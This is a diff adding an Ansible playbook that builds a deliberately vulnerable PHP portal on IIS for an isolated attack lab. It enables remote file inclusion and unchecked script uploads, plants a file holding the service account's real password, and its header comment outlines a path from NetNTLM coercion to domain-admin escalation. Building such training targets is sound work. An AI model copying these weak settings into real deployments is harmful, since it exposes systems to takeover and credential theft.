@@ -1,0 +1,214 @@
+---
+# =====================================================================
+# Deliberately vulnerable PHP app on IIS — the Hawkins National
+# Laboratory portal (LAB-SYSTEM01).  MAD lab target, isolated use only.
+#
+#   Flaw 1 (RFI/LFI): intel.php includes a caller-controlled ?file=.
+#                     php.ini below sets allow_url_include=On, so a
+#                     remote ?file=http://attacker/... is included AND
+#                     a UNC ?file=\\attacker\x coerces the app-pool
+#                     identity's NetNTLM out to a listener.
+#   Flaw 2 (upload)  : upload.php (field "evidence") writes any file to
+#                     /uploads with no checks; the PHP handler maps *.php
+#                     everywhere, so an uploaded script is reachable ->
+#                     foothold as the app-pool identity (svc.web).
+#
+# The app pool runs as LAB\svc.web and Anonymous auth is set to the pool
+# identity, so both the foothold and the coerced hash are svc.web. From
+# there the AD side (LAB-PRIV-01 SeEnableDelegationPrivilege + LAB-ACL-01
+# KCD write on BRENNER-DC02$) opens the child-DA path.
+# All of this is intentional. Do not "harden" it inside the lab.
+# =====================================================================
+
+- name: Install IIS with CGI (FastCGI for PHP)
+  ansible.windows.win_feature:
+    name:
+      - Web-Server
+      - Web-CGI
+      - Web-Common-Http
+      - Web-Static-Content
+      - Web-Default-Doc
+      - Web-Dir-Browsing
+    include_management_tools: true
+    state: present
+  register: iis_feat
+
+# Installing the IIS feature can briefly destabilise WinRM; give it a moment.
+- name: Settle after IIS feature install
+  ansible.windows.win_wait_for:
+    timeout: 15
+  when: iis_feat is changed
+
+- name: Ensure Chocolatey is installed
+  ansible.windows.win_shell: |
+    if (-not (Get-Command choco.exe -ErrorAction SilentlyContinue)) {
+      Set-ExecutionPolicy Bypass -Scope Process -Force
+      [System.Net.ServicePointManager]::SecurityProtocol = 3072
+      iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))
+    }
+  ignore_errors: true
+
+- name: Install PHP via Chocolatey
+  ansible.windows.win_shell: >-
+    choco install php -y --no-progress --execution-timeout=3600
+  register: choco_php
+  changed_when: choco_php.rc == 0
+  failed_when: false   # 3010/1641 = success-but-reboot; never block the lab
+
+- name: Locate the PHP install directory
+  ansible.windows.win_shell: |
+    $d = Get-ChildItem C:\tools\php* -Directory -EA SilentlyContinue |
+         Sort-Object Name -Descending | Select-Object -First 1
+    if (-not $d) { $d = Get-ChildItem 'C:\Program Files\PHP\*' -Directory -EA SilentlyContinue |
+         Sort-Object Name -Descending | Select-Object -First 1 }
+    if (-not $d) { throw 'PHP install directory not found' }
+    $d.FullName
+  register: php_dir
+  changed_when: false
+
+- name: Write a deliberately-weak php.ini (RFI + permissive uploads)
+  ansible.windows.win_copy:
+    dest: "{{ php_dir.stdout | trim }}\\php.ini"
+    content: |
+      [PHP]
+      engine = On
+      short_open_tag = On
+      display_errors = On
+      error_reporting = E_ALL & ~E_DEPRECATED & ~E_NOTICE
+      ; --- DELIBERATE WEAKNESS: remote file inclusion ---
+      allow_url_fopen = On
+      allow_url_include = On
+      ; --- DELIBERATE WEAKNESS: wide-open uploads ---
+      file_uploads = On
+      upload_max_filesize = 64M
+      post_max_size = 64M
+      max_execution_time = 120
+      ; FastCGI under IIS
+      cgi.fix_pathinfo = 1
+      cgi.force_redirect = 0
+      fastcgi.impersonate = 1
+      extension_dir = "ext"
+
+# win_powershell (script: is a named param) so the body is NOT run through
+# Ansible's argument splitter — apostrophes in comments and mixed quotes are
+# then harmless (a plain win_shell here fails to load with "unbalanced jinja2
+# block or quotes").
+- name: Register PHP as a FastCGI handler in IIS
+  ansible.windows.win_powershell:
+    script: |
+      $cgi = Join-Path '{{ php_dir.stdout | trim }}' 'php-cgi.exe'
+      $appcmd = "$env:windir\system32\inetsrv\appcmd.exe"
+      # FastCGI application (idempotent: remove then add)
+      & $appcmd set config /section:system.webServer/fastCgi "/-[fullPath='$cgi']" 2>$null | Out-Null
+      & $appcmd set config /section:system.webServer/fastCgi "/+[fullPath='$cgi',instanceMaxRequests='10000']" | Out-Null
+      # Handler mapping for *.php
+      & $appcmd set config /section:system.webServer/handlers "/-[name='PHP_via_FastCGI']" 2>$null | Out-Null
+      & $appcmd set config /section:system.webServer/handlers "/+[name='PHP_via_FastCGI',path='*.php',verb='*',modules='FastCgiModule',scriptProcessor='$cgi',resourceType='Either',requireAccess='Script']" | Out-Null
+      # index.php is declared by the app web.config; ensure it is NOT also added
+      # at the server (applicationHost) level, or the merged defaultDocument
+      # collection has a duplicate and IIS returns HTTP 500 at the site root
+      # (while index.php keeps working). Remove any server-level copy.
+      & $appcmd set config /section:system.webServer/defaultDocument "/-files.[value='index.php']" 2>$null | Out-Null
+      $Ansible.Changed = $true
+
+- name: Remove the stock IIS landing pages
+  ansible.windows.win_shell: |
+    Remove-Item C:\inetpub\wwwroot\iisstart.htm,C:\inetpub\wwwroot\iisstart.png -Force -EA SilentlyContinue
+    "ok"
+  changed_when: false
+
+- name: Deploy the Hawkins National Laboratory portal
+  ansible.windows.win_copy:
+    src: hawkins-lab/
+    dest: C:\inetpub\wwwroot\
+  register: app_drop
+  until: app_drop is succeeded
+  retries: 5
+  delay: 10
+
+- name: Ensure the secrets dir exists
+  ansible.windows.win_file:
+    path: C:\inetpub\secrets
+    state: directory
+
+- name: Make the uploads dir writable AND script-executable (intentional)
+  ansible.windows.win_shell: |
+    New-Item -ItemType Directory -Force C:\inetpub\wwwroot\uploads | Out-Null
+    icacls C:\inetpub\wwwroot\uploads /grant "IUSR:(OI)(CI)M" 2>$null
+    icacls C:\inetpub\wwwroot\uploads /grant "IIS_IUSRS:(OI)(CI)M" 2>$null
+    # allow the PHP handler + write access to the app-pool identity
+    icacls C:\inetpub\wwwroot\uploads /grant "{{ v.params.app_pool_identity }}:(OI)(CI)M" 2>$null
+    # let /uploads be listed (cosmetic: the portal links to it)
+    & "$env:windir\system32\inetsrv\appcmd.exe" set config "Default Web Site/uploads" /section:directoryBrowse /enabled:true 2>$null | Out-Null
+    "ok"
+  changed_when: false
+
+# The app pool must authenticate as svc.web with that account's REAL password —
+# the one it was created with in data/users_lab.yml — NOT a generic lab
+# password. A mismatch means the worker process can't start and IIS serves
+# HTTP 503 (Service Unavailable). Resolve it from the same data file that
+# created the account, so the two can never drift apart.
+- name: Resolve the app-pool account's real password from the domain data file
+  include_vars:
+    file: "{{ playbook_dir }}/../../data/{{ objects_data_file }}"
+    name: webobjdata
+
+- name: Set the app-pool password fact (svc.web's real password)
+  set_fact:
+    app_pool_pw: "{{ (webobjdata.users | selectattr('samaccountname', 'in', v.params.app_pool_identity) | map(attribute='password') | first) | default(lab_weak_password, true) }}"
+
+# A domain-user app-pool identity performs a BATCH logon. Without the
+# "Log on as a batch job" right the pool will not start (HTTP 503 /
+# "service unavailable"). Grant it first — this is what the PHASE 2 doc
+# calls out as the step people miss.
+- name: Grant svc.web the batch-logon right (so the app pool can start)
+  ansible.windows.win_user_right:
+    name: SeBatchLogonRight
+    users:
+      - "{{ v.params.app_pool_identity }}"
+    action: add
+  ignore_errors: true
+
+- name: Run the app pool as the service account (foothold identity)
+  community.windows.win_iis_webapppool:
+    name: DefaultAppPool
+    state: started
+    attributes:
+      processModel.identityType: SpecificUser
+      processModel.userName: "{{ v.params.app_pool_identity }}"
+      processModel.password: "{{ app_pool_pw }}"
+      processModel.loadUserProfile: true
+  register: pool_identity
+  ignore_errors: true
+
+# Anonymous auth normally runs as IUSR. Point it at the application-pool
+# identity instead (empty userName = "use app pool identity"), so that both
+# local file access AND the UNC/RFI-coerced NetNTLM go out as svc.web — the
+# whole point of the coercion step in PATH 1.
+- name: Set Anonymous authentication to the application-pool identity
+  ansible.windows.win_shell: >-
+    & "$env:windir\system32\inetsrv\appcmd.exe" set config "Default Web Site"
+    /section:anonymousAuthentication /userName:"" /commit:apphost
+  changed_when: true
+  ignore_errors: true
+
+- name: Warn if the app-pool identity could not be set
+  ansible.builtin.debug:
+    msg: >-
+      Could not set DefaultAppPool to {{ v.params.app_pool_identity }} — check the
+      account exists and lab_weak_password is correct. The site still runs
+      under the default identity; re-run [2] once ad-objects has created the user.
+  when: pool_identity is failed
+
+- name: Plant a sensitive file for the inclusion flaw to reach (breadcrumb)
+  ansible.windows.win_copy:
+    dest: C:\inetpub\secrets\db.config
+    content: |
+      <connectionStrings>
+        <add name="lab" connectionString="Server=ARCADE-PC01;User=svc.web;Password={{ app_pool_pw }}" />
+      </connectionStrings>
+
+- name: Restart IIS to pick up the PHP handler
+  ansible.windows.win_shell: iisreset /restart
+  changed_when: true
+  ignore_errors: true
